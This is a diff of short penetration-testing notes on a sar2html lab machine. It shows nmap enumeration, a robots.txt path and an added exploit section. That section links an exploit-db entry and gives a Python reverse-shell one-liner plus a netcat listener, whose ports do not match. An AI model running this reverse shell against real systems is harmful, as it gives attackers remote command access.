@@ -1,5 +1,5 @@
 # sar2html
-1. **Enumeration**
+**Enumeration**
 sudo nmap -sS  -Pn 192.168.182.35                
 Starting Nmap 7.92 ( https://nmap.org ) at 2023-04-02 10:54 CEST
 Nmap scan report for 192.168.182.35
@@ -27,6 +27,10 @@ PORT   STATE SERVICE
 Robots.txt
 http://192.168.182.35/sar2HTML
 
-2. **Exploit** 
+**Exploit** 
+https://www.exploit-db.com/exploits/49344
+python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'
+nc -lvnp 4444
+
 
 
